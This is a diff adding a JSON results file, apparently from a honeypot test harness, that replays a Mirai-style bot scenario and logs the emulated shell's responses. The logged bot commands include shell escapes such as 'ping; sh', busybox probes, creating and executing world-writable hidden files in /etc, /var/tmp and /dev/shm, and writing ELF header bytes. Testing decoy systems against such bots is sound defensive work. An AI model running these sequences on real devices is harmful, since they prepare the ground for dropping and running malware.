@@ -1,0 +1,84 @@
+{
+ "scenario": "scenarios/01-bot-mirai.txt",
+ "port": 2227,
+ "results": [
+  {
+   "cmd": "enable",
+   "output": "-bash: enable: command not found",
+   "seconds": 0.05,
+   "prompt_returned": true
+  },
+  {
+   "cmd": "system",
+   "output": "-bash: system: command not found",
+   "seconds": 0.05,
+   "prompt_returned": true
+  },
+  {
+   "cmd": "shell",
+   "output": "-bash: shell: command not found",
+   "seconds": 0.05,
+   "prompt_returned": true
+  },
+  {
+   "cmd": "sh",
+   "output": "",
+   "seconds": 0.05,
+   "prompt_returned": true
+  },
+  {
+   "cmd": "linuxshell",
+   "output": "sh: linuxshell: command not found",
+   "seconds": 0.05,
+   "prompt_returned": true
+  },
+  {
+   "cmd": "ping; sh",
+   "output": "Usage: ping [-LRUbdfnqrvVaA] [-c count] [-i interval] [-w deadline]\n            [-p pattern] [-s packetsize] [-t ttl] [-I interface or address]\n            [-M mtu discovery hint] [-S sndbuf]\n            [ -T timestamp option ] [ -Q tos ] [hop1 ...] destination",
+   "seconds": 0.1,
+   "prompt_returned": true
+  },
+  {
+   "cmd": "/bin/busybox HISILICON",
+   "output": "HISILICON: applet not found",
+   "seconds": 0.05,
+   "prompt_returned": true
+  },
+  {
+   "cmd": "/bin/busybox cat /proc/self/exe || cat /proc/self/exe",
+   "output": "ELF\u0001\u0001\u0001\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0002\u0000(\u0000\u0001\u0000\u0000\u0000T\u0000\u0001\u00004\u0000\u0000\u0000�\u0000\u0000\u0000\u0000\u0002\u0000\u00054\u0000 \u0000\u0001\u0000(\u0000\u0004\u0000\u0003\u0000\u0001\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0001\u0000\u0000\u0000\u0001\u0000X\u0000\u0000\u0000X\u0000\u0000\u0000\u0005\u0000\u0000\u0000\u0000\u0000\u0001\u0000\u0000\u0000��A\u0011\u0000\u0000\u0000aeabi\u0000\u0001\u0007\u0000\u0000\u0000\b\u0001\u0000.shstrtab\u0000.text\u0000.ARM.attributes\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u000b\u0000\u0000\u0000\u0001\u0000\u0000\u0000\u0006\u0000\u0000\u0000T\u0000\u0001\u0000T\u0000\u0000\u0000\u0004\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0004\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0011\u0000\u0000\u0000\u0003\u0000\u0000p\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000X\u0000\u0000\u0000\u0012\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0001\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0001\u0000\u0000\u0000\u0003\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000j\u0000\u0000\u0000!\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0000\u0001\u0000\u0000\u0000\u0000\u0000\u0000\u0000",
+   "seconds": 0.05,
+   "prompt_returned": true
+  },
+  {
+   "cmd": ">/etc/.f && chmod 777 /etc/.f && /etc/.f && cd /etc/;",
+   "output": "",
+   "seconds": 0.05,
+   "prompt_returned": true
+  },
+  {
+   "cmd": ">/var/tmp/.f && chmod 777 /var/tmp/.f && /var/tmp/.f && cd /var/tmp/;",
+   "output": "",
+   "seconds": 0.05,
+   "prompt_returned": true
+  },
+  {
+   "cmd": ">/dev/shm/.f && chmod 777 /dev/shm/.f && /dev/shm/.f && cd /dev/shm/;",
+   "output": "",
+   "seconds": 0.05,
+   "prompt_returned": true
+  },
+  {
+   "cmd": "ls -la /etc/.f",
+   "output": "-rwxrwxrwx 1 root root 0 2026-10-20 17:14 /etc/.f",
+   "seconds": 0.05,
+   "prompt_returned": true
+  },
+  {
+   "cmd": "echo -ne '\\x7f\\x45\\x4c\\x46' >> .d && /bin/busybox HISILICON",
+   "output": "HISILICON: applet not found",
+   "seconds": 0.1,
+   "prompt_returned": true
+  }
+ ]
+}
